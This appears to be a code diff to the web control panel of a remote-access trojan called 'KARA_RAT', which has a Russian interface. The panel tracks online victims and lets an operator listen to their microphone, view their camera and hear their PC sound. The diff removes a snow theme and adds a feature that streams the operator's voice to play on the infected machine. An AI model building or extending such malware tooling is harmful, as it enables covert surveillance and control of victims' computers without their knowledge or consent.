@@ -9,7 +9,6 @@
 :root{--bg-wall:#0a0e17;--panel:rgba(17,22,31,0.95);--panel-2:rgba(26,32,44,0.95);--border:rgba(74,158,255,0.15);--border-light:rgba(74,158,255,0.3);--text:#e2e8f0;--text-muted:#94a3b8;--accent:#4a9eff;--green:#4ad04a;--red:#d04a4a;--gold:#fbbf24;--font:'Inter','Segoe UI',Tahoma,sans-serif;--font-mono:'Consolas','Courier New',monospace;}
 *{box-sizing:border-box;margin:0;padding:0}html,body{height:100%}
 body{font-family:var(--font);font-size:12px;color:var(--text);background:#0a0e17 url('windaxp.jpg') center center / cover no-repeat fixed;display:flex;flex-direction:column;overflow:hidden;user-select:none;position:relative;}
-#snow-canvas{position:fixed;top:0;left:0;width:100%;height:100%;pointer-events:none;z-index:0;opacity:0.5;}
 .glass{background:var(--panel);border:1px solid var(--border);box-shadow:0 4px 20px 0 rgba(0,0,0,0.5);}
 .topbar{height:48px;background:rgba(10,14,23,0.95);border-bottom:1px solid var(--border);display:flex;align-items:center;padding:0 20px;gap:20px;flex-shrink:0;z-index:100;}
 .logo{font-weight:700;font-size:16px;color:#fff;letter-spacing:1px;display:flex;align-items:center;gap:8px;text-shadow:0 0 10px rgba(74,158,255,0.5);}
@@ -103,11 +102,10 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
 </head>
 <body>
 <div class="garland"></div>
-<canvas id="snow-canvas"></canvas>
 
 <div class="topbar">
   <button class="mobile-menu-btn" onclick="toggleMobileMenu()">☰</button>
-  <div class="logo">KARA<span>_RAT</span> <span style="font-size: 12px; color: var(--gold); margin-left: 8px; text-shadow: 0 0 10px var(--gold);">❄️ Winter</span></div>
+  <div class="logo">KARA<span>_RAT</span></div>
   <div class="nav-links">
     <div class="nav-link active" onclick="openWindow('users')">Юзеры</div>
     <div class="nav-link" onclick="openWindow('forum')">Форум</div>
@@ -117,12 +115,15 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="nav-link" onclick="location.reload()">Обновить</div>
   </div>
   <div class="top-toolbar" style="margin-left:auto; display:flex; align-items:center; gap:12px;">
-    <div class="stats" style="color:var(--gold); font-weight:bold; font-size:12px; display:flex; align-items:center; gap:6px;">
-      <span id="topVictimCount">0</span> <span style="color:var(--text-muted);font-weight:400;font-size:11px;">онлайн</span>
-    </div>
-    <span class="fps-counter" id="fpsDisplay" style="color:var(--green); font-weight:bold; font-family:var(--font-mono); font-size:11px;">-- FPS</span>
     <select class="top-dropdown" style="background:rgba(26,32,44,0.8); border:1px solid var(--border); color:#fff; padding:6px 10px; border-radius:6px; outline:none;"><option>Сервер 1</option></select>
     <select class="top-dropdown" style="background:rgba(26,32,44,0.8); border:1px solid var(--border); color:#fff; padding:6px 10px; border-radius:6px; outline:none;"><option id="headerUsername">-</option></select>
+    
+    <!-- FPS и Онлайн сдвинуты вправо -->
+    <div style="width: 1px; height: 20px; background: var(--border); margin: 0 8px;"></div>
+    <span class="fps-counter" id="fpsDisplay" style="color:var(--green); font-weight:bold; font-family:var(--font-mono); font-size:11px;">-- FPS</span>
+    <div class="stats" style="color:var(--gold); font-weight:bold; font-size:12px; display:flex; align-items:center; gap:6px; margin-left: 8px;">
+      <span id="topVictimCount">0</span> <span style="color:var(--text-muted);font-weight:400;font-size:11px;">онлайн</span>
+    </div>
   </div>
 </div>
 
@@ -153,7 +154,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     </div>
 
     <div class="sidebar-footer">
-      ❄️ KARA RAT · Winter Edition<br>
+      KARA RAT · Control<br>
       Сделано для комфортной работы.
     </div>
   </div>
@@ -161,7 +162,8 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
   <div class="center-area">
     <div class="center-toolbar glass">
       <button class="btn-sm active" id="btn-admin" onclick="toggleBtn(this, 'admin')">Управление ВКЛ</button>
-      <button class="btn-sm" id="micBtn" onclick="toggleMic(this)">🎤 Микрофон ВЫКЛ</button>
+      <button class="btn-sm" id="micBtn" onclick="toggleMic(this)">🎤 Слушать ВЫКЛ</button>
+      <button class="btn-sm" id="voiceBtn" onclick="toggleVoice(this)">🎙️ Говорить ВЫКЛ</button>
       <button class="btn-sm" id="btn-sound" onclick="toggleBtn(this, 'sound')">🔊 Звук ПК ВЫКЛ</button>
       <button class="btn-sm" id="btn-cam" onclick="toggleCam(this)">📷 Камера</button>
       <div style="width: 1px; height: 16px; background: var(--border); margin: 0 4px;"></div>
@@ -537,16 +539,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
 </div>
 
 <script>
-const canvas = document.getElementById('snow-canvas');
-const ctx = canvas.getContext('2d');
-let W = window.innerWidth, H = window.innerHeight;
-canvas.width = W; canvas.height = H;
-let flakes = [];
-for (let i = 0; i < 20; i++) flakes.push({x:Math.random()*W,y:Math.random()*H,r:Math.random()*1.5+1,d:Math.random()*1+0.5,a:Math.random()*0.5+0.2});
-function drawSnow(){ctx.clearRect(0,0,W,H);ctx.fillStyle="#fff";for(let i=0;i<20;i++){let f=flakes[i];ctx.globalAlpha=f.a;ctx.beginPath();ctx.arc(f.x,f.y,f.r,0,Math.PI*2,true);ctx.fill();f.y+=f.d;f.x+=Math.sin(f.y/30)*0.5;if(f.y>H){f.y=-5;f.x=Math.random()*W;}}requestAnimationFrame(drawSnow);}
-drawSnow();
-window.addEventListener('resize', () => { W = window.innerWidth; H = window.innerHeight; canvas.width = W; canvas.height = H; });
-
 function $(id){ return document.getElementById(id); }
 function setText(id, v){ var el = $(id); if (el) el.innerText = v; }
 function escapeHtml(s){ return String(s == null ? '' : s).replace(/[&<>"']/g, function(m){ return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]; }); }
@@ -565,6 +557,9 @@ var meRole = 'user';
 var lastClientsData = [];
 var audioCtx = null;
 var isMicPlaying = false;
+var isVoiceSpeaking = false;
+var voiceStream = null;
+var voiceProcessor = null;
 var zTop = 10;
 var selectedProcPid = null;
 var lastFrameTime = 0, frameCount = 0, currentFps = 0;
@@ -908,16 +903,77 @@ window.toggleMic = function(btn){
     isMicPlaying = false;
     if (audioCtx.state === 'running') audioCtx.suspend();
     wsSend({ action:'command', client_id:currentClient, cmd:'stop_mic' });
-    if (btn) { btn.classList.remove('active'); btn.innerText = '🎤 Микрофон ВЫКЛ'; }
+    if (btn) { btn.classList.remove('active'); btn.innerText = '🎤 Слушать ВЫКЛ'; }
   } else {
     if (audioCtx.state === 'suspended') audioCtx.resume();
     isMicPlaying = true;
     window.__micNextTime = 0;
     wsSend({ action:'command', client_id:currentClient, cmd:'start_mic' });
-    if (btn) { btn.classList.add('active'); btn.innerText = '🎤 Микрофон ВКЛ'; }
+    if (btn) { btn.classList.add('active'); btn.innerText = '🎤 Слушать ВКЛ'; }
     console.log('[MIC] started, waiting for chunks...');
   }
 };
+
+// --- ГОЛОС С ПК (СЕРВЕР -> КЛИЕНТ) ---
+window.toggleVoice = async function(btn) {
+  if (!requireClient()) return;
+  if (isVoiceSpeaking) {
+    // Останавливаем
+    isVoiceSpeaking = false;
+    if (voiceStream) {
+      voiceStream.getTracks().forEach(track => track.stop());
+      voiceStream = null;
+    }
+    if (voiceProcessor) {
+      voiceProcessor.disconnect();
+      voiceProcessor = null;
+    }
+    wsSend({ action:'command', client_id:currentClient, cmd:'stop_voice' });
+    if (btn) { btn.classList.remove('active'); btn.innerText = '🎙️ Говорить ВЫКЛ'; }
+  } else {
+    // Запускаем
+    try {
+      voiceStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+      wsSend({ action:'command', client_id:currentClient, cmd:'start_voice' }); // Клиент включает плеер
+      
+      // Создаем аудио контекст для записи с микрофона
+      const audioCtxSend = new (window.AudioContext || window.webkitAudioContext)();
+      const source = audioCtxSend.createMediaStreamSource(voiceStream);
+      
+      // Используем ScriptProcessor для получения PCM данных
+      const bufferSize = 4096;
+      voiceProcessor = audioCtxSend.createScriptProcessor(bufferSize, 1, 1);
+      
+      voiceProcessor.onaudioprocess = function(e) {
+        if (!isVoiceSpeaking || !ws || ws.readyState !== WebSocket.OPEN) return;
+        const inputData = e.inputBuffer.getChannelData(0);
+        
+        // Конвертируем Float32 в Int16 (PCM)
+        const pcm16 = new Int16Array(inputData.length);
+        for (let i = 0; i < inputData.length; i++) {
+          let s = Math.max(-1, Math.min(1, inputData[i]));
+          pcm16[i] = s < 0 ? s * 0x8000 : s * 0x7FFF;
+        }
+        
+        // Отправляем бинарный пакет на сервер
+        const buffer = new Uint8Array(pcm16.buffer);
+        const payload = new Uint8Array(6 + buffer.length);
+        payload.set([86, 79, 73, 67, 69, 58]); // "VOICE:"
+        payload.set(buffer, 6);
+        ws.send(payload);
+      };
+      
+      source.connect(voiceProcessor);
+      voiceProcessor.connect(audioCtxSend.destination);
+      
+      isVoiceSpeaking = true;
+      if (btn) { btn.classList.add('active'); btn.innerText = '🎙️ Говорить ВКЛ'; }
+    } catch(e) {
+      alert('Не удалось получить доступ к микрофону: ' + e.message);
+    }
+  }
+};
+// -------------------------------------
 
 function renderProcs(procs) {
   var tbody = $('procBody');
